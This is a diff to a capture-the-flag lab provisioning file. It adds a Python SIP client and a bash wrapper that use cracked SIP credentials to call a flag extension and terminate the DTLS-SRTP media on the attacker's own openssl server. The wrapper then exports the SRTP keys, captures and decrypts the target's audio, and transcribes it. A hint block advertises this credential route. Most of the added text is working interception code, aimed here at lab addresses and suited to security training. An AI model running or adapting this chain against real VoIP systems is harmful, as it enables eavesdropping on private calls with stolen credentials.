@@ -426,13 +426,158 @@ write_files:
         fingerprint)
           openssl x509 -in "$CERT" -noout -fingerprint -sha256 | sed 's/.*=//' ;;
         serve)
+          # no -quiet: that would suppress the exported "Keying material:" line
           exec openssl s_server -dtls1_2 -cert "$CERT" -key "$CERT" -accept "${2:?port}" \
-            -use_srtp SRTP_AES128_CM_SHA1_80 -keymatexport EXTRACTOR-dtls_srtp -keymatexportlen 60 -quiet ;;
+            -use_srtp SRTP_AES128_CM_SHA1_80 -keymatexport EXTRACTOR-dtls_srtp -keymatexportlen 60 ;;
         connect)
           exec openssl s_client -dtls1_2 -connect "${2:?host}:${3:?port}" \
-            -use_srtp SRTP_AES128_CM_SHA1_80 -keymatexport EXTRACTOR-dtls_srtp -keymatexportlen 60 -quiet ;;
+            -use_srtp SRTP_AES128_CM_SHA1_80 -keymatexport EXTRACTOR-dtls_srtp -keymatexportlen 60 ;;
         *) echo "serve|connect|fingerprint"; exit 1 ;;
       esac
+  - path: /opt/ctf/mitm/dtls-cred-call.py
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env python3
+      # Stage 5b, credential route: with a DTLS endpoint's cracked SIP creds the
+      # attacker IS a valid DTLS peer. Place a DTLS-SRTP call to the flag extension
+      # but steer media to our own openssl DTLS server (a=fingerprint = ours,
+      # a=setup:passive) so WE terminate DTLS and the target streams the flag SRTP to
+      # us. Env: TARGET, SIPUSER, SIPPASS, EXT, LIP, LPORT.  args: <our-fp> <mediaport>
+      import socket, hashlib, re, sys, time, uuid, os
+      FP = sys.argv[1]; MP = int(sys.argv[2])
+      DOM = os.environ.get("TARGET", "10.13.37.10")
+      USER = os.environ.get("SIPUSER", "121"); PW = os.environ.get("SIPPASS", "voip2024")
+      EXT = os.environ.get("EXT", "701")
+      LIP = os.environ.get("LIP", "10.13.37.30"); LPORT = int(os.environ.get("LPORT", "5080"))
+      TARGET = (DOM, 5060)
+      s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); s.bind((LIP, LPORT)); s.settimeout(3)
+      def md5(x): return hashlib.md5(x.encode()).hexdigest()
+      def digest(method, uri, realm, nonce):
+          ha1 = md5(f"{USER}:{realm}:{PW}"); ha2 = md5(f"{method}:{uri}")
+          return md5(f"{ha1}:{nonce}:{ha2}")
+      def mkbranch(): return "z9hG4bK" + uuid.uuid4().hex[:16]
+      callid = "inv-" + uuid.uuid4().hex[:10]; fromtag = uuid.uuid4().hex[:8]
+      ruri = f"sip:{EXT}@{DOM}"
+      sdp = ("v=0\r\n"
+             f"o=atk 0 0 IN IP4 {LIP}\r\n"
+             "s=ctf\r\n"
+             f"c=IN IP4 {LIP}\r\n"
+             "t=0 0\r\n"
+             f"m=audio {MP} UDP/TLS/RTP/SAVPF 0 101\r\n"
+             "a=rtpmap:0 PCMU/8000\r\n"
+             "a=rtpmap:101 telephone-event/8000\r\n"
+             "a=fmtp:101 0-15\r\n"
+             "a=setup:passive\r\n"
+             "a=connection:new\r\n"
+             f"a=fingerprint:sha-256 {FP}\r\n"
+             "a=sendrecv\r\n"
+             "a=ptime:20\r\n")
+      def invite(cseq, auth=None):
+          h = [f"INVITE {ruri} SIP/2.0",
+               f"Via: SIP/2.0/UDP {LIP}:{LPORT};branch={mkbranch()};rport",
+               "Max-Forwards: 70",
+               f"From: <sip:{USER}@{DOM}>;tag={fromtag}",
+               f"To: <sip:{EXT}@{DOM}>",
+               f"Call-ID: {callid}",
+               f"CSeq: {cseq} INVITE",
+               f"Contact: <sip:{USER}@{LIP}:{LPORT}>",
+               "Content-Type: application/sdp"]
+          if auth: h.append(auth)
+          h += [f"Content-Length: {len(sdp)}", "", sdp]
+          s.sendto("\r\n".join(h).encode(), TARGET)
+      def recv(t=3):
+          s.settimeout(t)
+          try: d, _ = s.recvfrom(65535); return d.decode("utf-8", "replace")
+          except socket.timeout: return ""
+      def authhdr(resp, method, uri):
+          m = re.search(r"(WWW-Authenticate|Proxy-Authenticate):\s*Digest\s*(.*)", resp, re.I)
+          if not m: return None
+          params = dict(re.findall(r'(\w+)="?([^",\r\n]+)"?', m.group(2)))
+          hdr = "Proxy-Authorization" if "Proxy-Auth" in m.group(1) else "Authorization"
+          return (f'{hdr}: Digest username="{USER}", realm="{params.get("realm","")}", '
+                  f'nonce="{params.get("nonce","")}", uri="{uri}", '
+                  f'response="{digest(method, uri, params.get("realm",""), params.get("nonce",""))}", algorithm=MD5')
+      invite(1)
+      r = recv()
+      print("INVITE#1:", r.split("\r\n")[0] if r else "no-resp")
+      if " 401 " in r or " 407 " in r:
+          invite(2, authhdr(r, "INVITE", ruri))
+      final = ""; totag = ""; contact = ""
+      end = time.time() + 6
+      while time.time() < end:
+          r = recv(2)
+          if not r: continue
+          print("resp:", r.split("\r\n")[0])
+          mt = re.search(r"To:.*tag=([^\r\n;]+)", r)
+          if mt: totag = mt.group(1)
+          mc = re.search(r"Contact:\s*<([^>]+)>", r)
+          if mc: contact = mc.group(1)
+          if re.search(r"SIP/2.0 2\d\d", r): final = r; break
+          if re.search(r"SIP/2.0 [4-6]\d\d", r) and " 401 " not in r: final = r; break
+      if re.search(r"SIP/2.0 2\d\d", final or ""):
+          ack = [f"ACK {contact or ruri} SIP/2.0",
+                 f"Via: SIP/2.0/UDP {LIP}:{LPORT};branch={mkbranch()};rport",
+                 "Max-Forwards: 70", f"From: <sip:{USER}@{DOM}>;tag={fromtag}",
+                 f"To: <sip:{EXT}@{DOM}>;tag={totag}", f"Call-ID: {callid}",
+                 "CSeq: 2 ACK", "Content-Length: 0", "", ""]
+          s.sendto("\r\n".join(ack).encode(), TARGET)
+          print("ACK sent; holding call for media...")
+          time.sleep(24)
+          bye = [f"BYE {contact or ruri} SIP/2.0",
+                 f"Via: SIP/2.0/UDP {LIP}:{LPORT};branch={mkbranch()};rport",
+                 "Max-Forwards: 70", f"From: <sip:{USER}@{DOM}>;tag={fromtag}",
+                 f"To: <sip:{EXT}@{DOM}>;tag={totag}", f"Call-ID: {callid}",
+                 "CSeq: 3 BYE", "Content-Length: 0", "", ""]
+          s.sendto("\r\n".join(bye).encode(), TARGET)
+          print("BYE sent")
+      else:
+          print("call NOT established; final:", (final.split("\r\n")[0] if final else "none"))
+          sys.exit(1)
+  - path: /opt/ctf/mitm/dtls-cred-extract.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      # Stage 5b, credential route -- one-shot: terminate DTLS-SRTP as a cracked
+      # endpoint, export the SRTP key, decrypt the target's flag media and transcribe.
+      # Needs the DTLS endpoint's SIP creds (default 121/voip2024 -> ext 701).
+      # Env: TARGET, SIPUSER, SIPPASS, EXT, LIP, IFACE, MP.  Arg: [outdir]
+      set -uo pipefail
+      IFACE="${IFACE:-lab0}"; TGT="${TARGET:-10.13.37.10}"; ME="${LIP:-10.13.37.30}"
+      MP="${MP:-40000}"; OUTD="${1:-$HOME/dtls-out}"
+      mkdir -p "$OUTD"; cd "$OUTD"
+      FP="$(/opt/ctf/mitm/dtls-keyexport.sh fingerprint)"
+      [ -n "$FP" ] || { echo "no cert fingerprint; check dtls-keyexport.sh"; exit 1; }
+      echo "[*] our DTLS fingerprint: $FP"
+      echo "[*] capturing media on $IFACE ($ME <-> $TGT)"
+      sudo tcpdump -i "$IFACE" -s0 -U -w cap.pcap "udp and host $ME and host $TGT" >/dev/null 2>&1 &
+      TCPD=$!; sleep 1
+      # attacker DTLS-SRTP server on the media port; keep stdin open so the DTLS
+      # association survives while the flag plays.
+      ( tail -f /dev/null | /opt/ctf/mitm/dtls-keyexport.sh serve "$MP" > ssl.log 2>&1 ) &
+      sleep 1
+      echo "[*] placing DTLS-SRTP call as ${SIPUSER:-121} -> ${EXT:-701}"
+      MP="$MP" LIP="$ME" TARGET="$TGT" python3 /opt/ctf/mitm/dtls-cred-call.py "$FP" "$MP" 2>&1 | sed 's/^/[sip] /'
+      sleep 2
+      sudo kill "$TCPD" 2>/dev/null; pkill -f 'openssl s_server' 2>/dev/null; pkill -f 'tail -f /dev/null' 2>/dev/null
+      sleep 1; sudo chmod a+r cap.pcap 2>/dev/null
+      KM="$(grep -i 'Keying material:' ssl.log | tail -1 | sed 's/.*[Mm]aterial: *//' | tr -d ' \r')"
+      if [ "${#KM}" -ne 120 ]; then echo "!! SRTP keymat not exported (len=${#KM}). ssl.log:"; tail -8 ssl.log; exit 1; fi
+      # target is the DTLS client (we offered setup:passive) -> it encrypts with the
+      # CLIENT write key/salt: key=hex[0:32], salt=hex[64:92].
+      CK="${KM:0:32}"; CS="${KM:64:28}"
+      B64="$(python3 -c "import binascii,base64;print(base64.b64encode(binascii.unhexlify('$CK'+'$CS')).decode())")"
+      echo "[*] exported SRTP key (base64, client key||salt): $B64"
+      # isolate the target's SRTP media (drop the DTLS handshake records) and decrypt
+      tshark -r cap.pcap -Y "ip.src==$TGT && udp.dstport==$MP && !dtls" -w media.pcap 2>/dev/null
+      echo "[*] captured media packets: $(tshark -r media.pcap 2>/dev/null | wc -l)"
+      srtp-decrypt -k "$B64" < media.pcap > dec.txt 2>dec.log || { echo "srtp-decrypt failed:"; cat dec.log; exit 1; }
+      text2pcap -t "%M:%S." -u 10000,10000 dec.txt dec.pcap 2>/dev/null
+      echo "[*] cleartext RTP -> $OUTD/dec.pcap"
+      /opt/ctf/extract-media.sh dec.pcap "$OUTD" 2>&1 | tail -3
+      W="$(ls "$OUTD"/stream-*.wav 2>/dev/null | head -1)"
+      [ -n "$W" ] || { echo "no WAV produced"; exit 1; }
+      echo "[*] transcribing $W (verify the flag by ear):"
+      /opt/ctf/transcribe.sh "$W" 2>/dev/null || true
   - path: /opt/ctf/mitm/run-mitm.sh
     permissions: '0755'
     content: |
@@ -453,6 +598,13 @@ write_files:
       echo "5) bridge DTLS + export keys: dtls-keyexport.sh serve/connect on the media ports (prints SRTP key|salt)"
       echo "6) decrypt with the leg key:  /opt/ctf/srtp-dtls-decrypt.sh <mitm-capture.pcap> --srtp-key <exported-b64>"
       echo "Then extract-media.sh for the flag audio. See docs/FLAGS.md and docs/HINTS.md."
+      echo
+      echo "== shortcut: credential route (no ARP spoof needed) =="
+      echo "If you cracked a DTLS endpoint's SIP creds (svcrack / cti-crack), you"
+      echo "ARE a valid DTLS peer: place the call yourself and terminate DTLS. One shot:"
+      echo "   SIPUSER=121 SIPPASS=voip2024 EXT=701 /opt/ctf/mitm/dtls-cred-extract.sh"
+      echo "It offers our fingerprint + setup:passive, exports the SRTP key via"
+      echo "openssl, then decrypts + transcribes the flag automatically."
 
   # ===== LOCAL MODELS (offline analysis; grounded + verifiable) =========
   - path: /opt/ctf/install-models.sh
